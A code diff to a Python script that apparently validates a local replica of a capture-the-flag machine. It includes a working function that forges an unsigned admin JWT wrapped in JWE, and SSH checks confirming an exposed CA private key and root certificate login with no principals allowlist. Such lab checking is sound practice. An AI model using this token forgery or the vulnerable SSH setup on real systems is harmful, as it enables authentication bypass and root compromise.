@@ -11,7 +11,7 @@ from pathlib import Path
 
 import paramiko
 import requests
-from jwcrypto import jwk, jwt
+from jwcrypto import jwk, jwe
 
 TARGET = os.environ.get("TARGET", "http://127.0.0.1:8080").rstrip("/")
 SSH_HOST = os.environ.get("SSH_HOST", "127.0.0.1")
@@ -63,11 +63,11 @@ def forge_admin_token():
     public_key = jwk.JWK(**key_data)
     now = datetime.now(timezone.utc)
     claims = {
-        "sub": "admin",
+        "sub": "0xdf",
         "role": "ROLE_ADMIN",
         "iss": "principal-platform",
         "iat": int(now.timestamp()),
-        "exp": int((now + timedelta(minutes=30)).timestamp()),
+        "exp": int((now + timedelta(hours=24)).timestamp()),
     }
 
     # Original HTB structure: compact alg=none PlainJWT with an empty
@@ -76,17 +76,12 @@ def forge_admin_token():
     inner_payload = b64url(json.dumps(claims, separators=(",", ":")).encode())
     plain_jwt = inner_header + "." + inner_payload + "."
 
-    encrypted = jwt.JWT(
-        header={
-            "alg": "RSA-OAEP-256",
-            "enc": "A128GCM",
-            "cty": "JWT",
-            "kid": key_data.get("kid", "enc-key-1"),
-        },
-        claims=plain_jwt,
+    encrypted = jwe.JWE(
+        plaintext=plain_jwt.encode(),
+        protected=json.dumps({"alg": "RSA-OAEP-256", "enc": "A256GCM"}),
+        recipient=public_key,
     )
-    encrypted.make_encrypted_token(public_key)
-    return encrypted.serialize()
+    return encrypted.serialize(compact=True)
 
 
 def check_public_business():
@@ -258,6 +253,16 @@ def check_ssh_chain():
             "deployers member can read the real OpenSSH CA private key"
         )
 
+        status, ca_fingerprint, error = ssh_command(client, "ssh-keygen -lf /opt/principal/ssh/ca.pub")
+        require(
+            status == 0 and "RSA 4096" in ca_fingerprint,
+            "the exposed SSH CA is the original RSA 4096-bit key type"
+        )
+        status, ca_readme, error = ssh_command(client, "cat /opt/principal/ssh/README.txt")
+        require(
+            status == 0 and "RSA 4096-bit" in ca_readme and "2025-11-15" in ca_readme,
+            "the CA README identifies its automation purpose and key details"
+        )
         status, ca_config, error = ssh_command(client, "cat /etc/ssh/sshd_config.d/60-principal.conf")
         require(
             status == 0 and "TrustedUserCAKeys /opt/principal/ssh/ca.pub" in ca_config,
@@ -266,9 +271,10 @@ def check_ssh_chain():
         status, base_config, error = ssh_command(client, "cat /etc/ssh/sshd_config")
         require(
             status == 0
-            and "PermitRootLogin prohibit-password" in base_config
+            and "UsePAM yes" in base_config
+            and "PermitRootLogin prohibit-password" in ca_config
             and "AuthorizedPrincipalsFile" not in base_config + ca_config,
-            "root permits certificate login and has no explicit principals allowlist"
+            "PAM is enabled, root permits certificate login and no principals allowlist is configured"
         )
 
         stat_status, permissions, error = ssh_command(
